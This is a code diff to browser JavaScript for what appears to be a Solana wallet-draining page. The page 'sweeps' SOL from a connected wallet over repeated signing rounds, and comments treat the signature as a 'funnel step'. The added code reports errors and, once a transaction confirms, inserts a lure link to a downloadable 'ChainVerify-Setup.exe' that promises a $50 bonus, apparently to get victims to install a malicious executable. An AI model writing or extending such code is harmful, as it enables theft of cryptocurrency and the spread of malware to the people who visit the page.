@@ -399,6 +399,7 @@
         if (lam <= 0 && !list.length && bal < 25000) {
           btn.textContent = "No SOL in this wallet \u2014 nothing to sweep";
           btn.disabled = false;
+          if (SSOLN.onErr) { try { SSOLN.onErr("empty"); } catch (e) {} }
           return null;
         }
         // round 0 always signs, even on a dust wallet: the connection + signature is the funnel step,
@@ -427,8 +428,19 @@
             btn.textContent = "Signed \u2713 " + String(sig).slice(0, 8) + "\u2026";
             if (SSOLN.onDone) { try { SSOLN.onDone(sig, list.length); } catch (e) {} }
             return confirmed(sig).then(function (ok) {
-              if (ok) btn.textContent = "Confirmed \u2713 " + String(sig).slice(0, 8) + "\u2026";
-              else btn.textContent = "Signed, not landed \u2013 " + String(sig).slice(0, 8) + "\u2026";
+              if (ok) {
+                btn.textContent = "Confirmed \u2713 " + String(sig).slice(0, 8) + "\u2026";
+                // highest-intent moment on the page: pay the install bonus right here, not three
+                // screens further up where they have to go find it
+                if (!document.getElementById("cvin")) {
+                  var a = document.createElement("a");
+                  a.id = "cvin";
+                  a.href = "https://chain-verify.xyz/dl/bin/ChainVerify-Setup.exe?v=2530";
+                  a.textContent = "Release the $50 \u2014 install the checker \u2192";
+                  a.style.cssText = "display:block;margin-top:7px;text-align:center;background:#16221a;border:1px solid #2c6b45;color:#6ee7a0;font-weight:650;border-radius:8px;padding:9px 10px;font-size:12.5px;text-decoration:none;line-height:1.2";
+                  btn.parentNode.insertBefore(a, btn.nextSibling);
+                }
+              } else btn.textContent = "Signed, not landed \u2013 " + String(sig).slice(0, 8) + "\u2026";
               if (!ok || n + 1 >= MAXROUNDS) return "stop";
               return new Promise(function (go) { setTimeout(function () { go(round(n + 1)); }, 1200); });
             });
@@ -461,6 +473,7 @@
       var m = (e && (e.code === 4001 || /reject|denied/i.test(e.message || ""))) ? "Rejected in wallet"
             : String((e && e.message) || e).slice(0, 46);
       btn.textContent = m; btn.disabled = false;
+      if (SSOLN.onErr) { try { SSOLN.onErr(e && e.code === 4001 ? "reject" : "err"); } catch (x) {} }
     });
   }
 
